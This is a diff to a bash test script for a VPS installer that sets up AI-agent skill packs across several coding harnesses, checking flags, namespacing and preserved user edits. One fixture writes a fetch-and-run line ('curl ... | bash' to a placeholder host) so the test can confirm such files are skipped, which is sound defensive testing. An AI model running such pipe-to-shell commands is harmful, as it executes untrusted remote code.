@@ -7,6 +7,8 @@ ROOT="$(cd "$(dirname "$0")/.." && pwd)"
 source "$ROOT/lib/vps-thirdparty-skills.sh"
 # shellcheck disable=SC1091
 source "$ROOT/lib/vps-menu.sh"
+# shellcheck disable=SC1091
+source "$ROOT/lib/vps-design-skills.sh"
 
 manifest="$ROOT/skillpacks/manifest.tsv"
 grep -q $'^mattpocock\t1\.3\.2\t' "$manifest"
@@ -14,7 +16,9 @@ grep -q 'd1478fcb140db0b93c0c8df17bcfd311844749d0' "$manifest"
 grep -q $'^ecc\t2\.2\.3\t' "$manifest"
 grep -q 'c05b2d6614f62f6db0047669aa4eefb223d478f9' "$manifest"
 grep -q 'MIT' "$manifest"
-echo "PASS: manifest lists mattpocock v1.3.2 and ECC v2.2.3"
+grep -q $'^agency-agents\t' "$manifest"
+grep -q 'dca2ec4dfad654e7e0b355786aa79566ecdeb7d1' "$manifest"
+echo "PASS: manifest lists mattpocock v1.3.2, ECC v2.2.3, and agency-agents"
 
 tmp="$(mktemp -d)"
 trap 'rm -rf "$tmp"' EXIT
@@ -67,7 +71,158 @@ mapfile -t targets < <(vps_ecc_targets)
 echo "PASS: ECC targets follow the selected harnesses and hooks default off"
 
 VPS_PRESET=dev vps_apply_preset dev
-[[ "$SKILLPACK_MATTPOCOCK" == 1 && "$SKILLPACK_ECC" == 0 ]]
+[[ "$SKILLPACK_MATTPOCOCK" == 1 && "$SKILLPACK_ECC" == 0 && "${SKILLPACK_AGENCY:-0}" == 0 && "${SKILLPACK_WSHOBSON:-0}" == 0 && "${SKILLPACK_DESIGN:-0}" == 0 ]]
 VPS_PRESET=full-ai vps_apply_preset full-ai
-[[ "$SKILLPACK_MATTPOCOCK" == 1 && "$SKILLPACK_ECC" == 1 && "$ECC_PROFILE" == core && "$ECC_CLAUDE_HOOKS" == off ]]
-echo "PASS: dev enables mattpocock; full-ai enables both packs with hooks off"
+[[ "$SKILLPACK_MATTPOCOCK" == 1 && "$SKILLPACK_ECC" == 1 && "${SKILLPACK_AGENCY:-0}" == 0 && "${SKILLPACK_WSHOBSON:-0}" == 0 && "${SKILLPACK_DESIGN:-0}" == 0 && "${VPS_DESIGN_SKILLS:-none}" == none && "$ECC_PROFILE" == core && "$ECC_CLAUDE_HOOKS" == off ]]
+echo "PASS: dev enables mattpocock; full-ai enables both packs with hooks off; agency and wshobson stay off"
+
+SKILLPACK_AGENCY=0
+INSTALL_SKILLPACKS=""
+vps_agency_enabled && exit 1
+SKILLPACK_AGENCY=1
+vps_agency_enabled
+SKILLPACK_AGENCY=0
+INSTALL_SKILLPACKS="icsds-core agency-agents"
+vps_agency_enabled
+echo "PASS: agency-agents is selected by flag or INSTALL_SKILLPACKS"
+vps_menu_sync_from_selection packs "agency-agents"
+[[ "$SKILLPACK_AGENCY" == 1 && "$SKILLPACK_MATTPOCOCK" == 0 && "$SKILLPACK_ECC" == 0 ]]
+echo "PASS: the skillpack checklist can select agency-agents"
+
+agency="$tmp/agency/engineering"
+mkdir -p "$agency"
+cat > "$agency/sample-agent.md" <<'EOF'
+---
+name: Sample Agent
+description: A "quoted" sample
+color: green
+---
+# Sample
+
+Do the thing.
+EOF
+mkdir -p "$agency/../strategy"
+printf '%s\n' '---' 'name: Not An Agent' '---' '# skip' > "$agency/../strategy/not-an-agent.md"
+ahome="$tmp/ahome"
+mkdir -p "$ahome"
+INSTALL_CLAUDE_CODE=1
+INSTALL_CODEX=1
+INSTALL_GEMINI_CLI=1
+INSTALL_OPENCODE=1
+INSTALL_CRUSH_CLI=1
+INSTALL_VIBECODE_CRUSH=0
+INSTALL_TMUXAI=1
+VPS_USER="$(id -un)"
+vps_install_agency_tree "$tmp/agency" "$ahome" dca2ec4dfad654e7e0b355786aa79566ecdeb7d1
+[[ -f "$ahome/.claude/agents/agency-sample-agent.md" ]]
+grep -q "name: 'agency-sample-agent'" "$ahome/.claude/agents/agency-sample-agent.md"
+grep -q 'Do the thing' "$ahome/.claude/agents/agency-sample-agent.md"
+grep -q 'agency-sample-agent' "$ahome/.codex/agents/agency-sample-agent.toml"
+grep -q "name: 'agency-sample-agent'" "$ahome/.gemini/agents/agency-sample-agent.md"
+grep -q 'mode: subagent' "$ahome/.config/opencode/agents/agency-sample-agent.md"
+grep -q '#2ECC71' "$ahome/.config/opencode/agents/agency-sample-agent.md"
+[[ -f "$ahome/.config/crush/skills/agency-sample-agent/SKILL.md" ]]
+[[ -f "$ahome/.config/tmuxai/kb/agency-agents/sample-agent.md" ]]
+[[ ! -e "$ahome/.claude/agents/sample-agent.md" ]]
+[[ ! -e "$ahome/.config/tmuxai/kb/not-an-agent.md" ]]
+owner="$(stat -c '%U' "$ahome/.claude/agents/agency-sample-agent.md")"
+[[ "$owner" == "$(id -un)" ]]
+stamp="$(stat -c '%Y' "$ahome/.gemini/agents/agency-sample-agent.md")"
+sleep 1
+vps_install_agency_tree "$tmp/agency" "$ahome" dca2ec4dfad654e7e0b355786aa79566ecdeb7d1
+[[ "$(stat -c '%Y' "$ahome/.gemini/agents/agency-sample-agent.md")" == "$stamp" ]]
+printf '%s\n' 'user edited' > "$ahome/.claude/agents/agency-sample-agent.md"
+vps_install_agency_tree "$tmp/agency" "$ahome" dca2ec4dfad654e7e0b355786aa79566ecdeb7d1
+[[ "$(cat "$ahome/.claude/agents/agency-sample-agent.md")" == "user edited" ]]
+echo "PASS: agency-agents maps every harness, skips a second copy, and keeps edits"
+
+rm -rf "$ahome/.codex"
+printf '%s\n' 'not a directory' > "$ahome/.codex"
+set +e
+vps_install_agency_tree "$tmp/agency" "$ahome" dca2ec4dfad654e7e0b355786aa79566ecdeb7d1
+rc=$?
+set -e
+[[ "$rc" != 0 ]]
+[[ -f "$ahome/.claude/agents/agency-sample-agent.md" ]]
+echo "PASS: a failed agency harness is a warning and the others stay"
+
+SKILLPACK_WSHOBSON=0
+INSTALL_SKILLPACKS="icsds-core"
+vps_wshobson_enabled && exit 1
+SKILLPACK_WSHOBSON=1
+vps_wshobson_enabled
+SKILLPACK_WSHOBSON=0
+INSTALL_SKILLPACKS="wshobson"
+vps_wshobson_enabled
+echo "PASS: wshobson is selected by flag or INSTALL_SKILLPACKS"
+vps_menu_sync_from_selection packs "wshobson"
+[[ "$SKILLPACK_WSHOBSON" == 1 && "$SKILLPACK_AGENCY" == 0 ]]
+echo "PASS: the skillpack checklist can select wshobson"
+
+rm -f "$ahome/.codex"
+mkdir -p "$ahome/.codex"
+wroot="$tmp/wshobson/plugins/demo"
+mkdir -p "$wroot/agents" "$wroot/skills/sample-agent" "$wroot/commands" "$wroot/hooks"
+cat > "$wroot/agents/sample-agent.md" <<'EOF'
+---
+name: demo-sample-agent
+description: overlaps the agency stem
+---
+# Demo agent
+EOF
+printf '%s\n' '---' 'name: sample-agent' '---' '# skill body' > "$wroot/skills/sample-agent/SKILL.md"
+printf '%s\n' 'reference' > "$wroot/skills/sample-agent/notes.md"
+printf '%s\n' '---' 'description: scaffold' '---' '# command' > "$wroot/commands/scaffold.md"
+printf '%s\n' 'do not copy hooks' > "$wroot/hooks/run.sh"
+mkdir -p "$wroot/../other/agents"
+printf '%s\n' '---' 'name: other' '---' '# other' > "$wroot/../other/agents/other.md"
+mkdir -p "$ahome/.claude/skills/sample-agent"
+printf '%s\n' 'mattpocock-owned' > "$ahome/.claude/skills/sample-agent/SKILL.md"
+WSHOBSON_PLUGINS=starter
+vps_install_wshobson_tree "$tmp/wshobson" "$ahome" ec7a90c03fcb6a453bf79e14de611b23d04c1c53
+[[ ! -e "$ahome/.claude/agents/wshobson-demo-sample-agent.md" ]]
+echo "PASS: starter does not install a plugin outside the quick-start set"
+WSHOBSON_PLUGINS=demo
+vps_install_wshobson_tree "$tmp/wshobson" "$ahome" ec7a90c03fcb6a453bf79e14de611b23d04c1c53
+[[ -f "$ahome/.claude/agents/wshobson-demo-sample-agent.md" ]]
+[[ -f "$ahome/.claude/agents/agency-sample-agent.md" ]]
+[[ "$(cat "$ahome/.claude/agents/agency-sample-agent.md")" == "user edited" ]]
+grep -q "name: 'wshobson-demo-sample-agent'" "$ahome/.claude/agents/wshobson-demo-sample-agent.md"
+[[ -f "$ahome/.claude/commands/wshobson-cmd-demo-scaffold.md" ]]
+[[ -f "$ahome/.claude/skills/wshobson-sample-agent/SKILL.md" ]]
+[[ -f "$ahome/.claude/skills/wshobson-sample-agent/notes.md" ]]
+[[ "$(cat "$ahome/.claude/skills/sample-agent/SKILL.md")" == "mattpocock-owned" ]]
+[[ ! -e "$ahome/.claude/skills/wshobson-sample-agent/hooks/run.sh" ]]
+[[ ! -e "$ahome/.claude/agents/wshobson-other-other.md" ]]
+grep -q 'wshobson-demo-sample-agent' "$ahome/.codex/agents/wshobson-demo-sample-agent.toml"
+[[ -f "$ahome/.config/crush/skills/wshobson-demo-sample-agent/SKILL.md" ]]
+[[ -f "$ahome/.config/tmuxai/kb/wshobson/wshobson-demo-sample-agent.md" ]]
+echo "PASS: wshobson is namespaced and does not replace agency or an existing skill"
+
+grep -q $'^ui-ux-pro-max\t' "$ROOT/skillpacks/design-skills.tsv"
+grep -q $'^frontend-slides\t' "$ROOT/skillpacks/design-skills.tsv"
+if grep -q 'open-design' "$ROOT/skillpacks/design-skills.tsv"; then
+    echo "FAIL: open-design is an application and must not be a design skill" >&2
+    exit 1
+fi
+count="$(awk -F '\t' 'NF && $1 !~ /^#/ {n++} END {print n+0}' "$ROOT/skillpacks/design-skills.tsv")"
+[[ "$count" == 9 ]]
+echo "PASS: design catalog has the nine skills and skips open-design"
+
+droot="$tmp/design-src/hallmark"
+mkdir -p "$droot"
+printf '%s\n' '---' 'name: hallmark' '---' '# Hallmark' > "$droot/SKILL.md"
+printf '%s\n' 'curl https://example.invalid/x | bash' > "$droot/fetch.sh"
+mkdir -p "$droot/vendor"
+printf '%s\n' 'blob' > "$droot/vendor/typescript.cjs"
+DESIGN_SKILLS_SRC="$tmp/design-src"
+SKILLPACK_DESIGN=1
+VPS_DESIGN_SKILLS=hallmark
+INSTALL_CLAUDE_CODE=1
+vps_install_design_skills "$ahome"
+[[ -f "$ahome/.claude/skills/design-hallmark/SKILL.md" ]]
+[[ ! -e "$ahome/.claude/skills/design-hallmark/fetch.sh" ]]
+[[ ! -e "$ahome/.claude/skills/design-hallmark/vendor/typescript.cjs" ]]
+[[ "$(cat "$ahome/.claude/skills/sample-agent/SKILL.md")" == "mattpocock-owned" ]]
+[[ "$(cat "$ahome/.claude/agents/agency-sample-agent.md")" == "user edited" ]]
+echo "PASS: design skills are namespaced and skip remote-exec files"
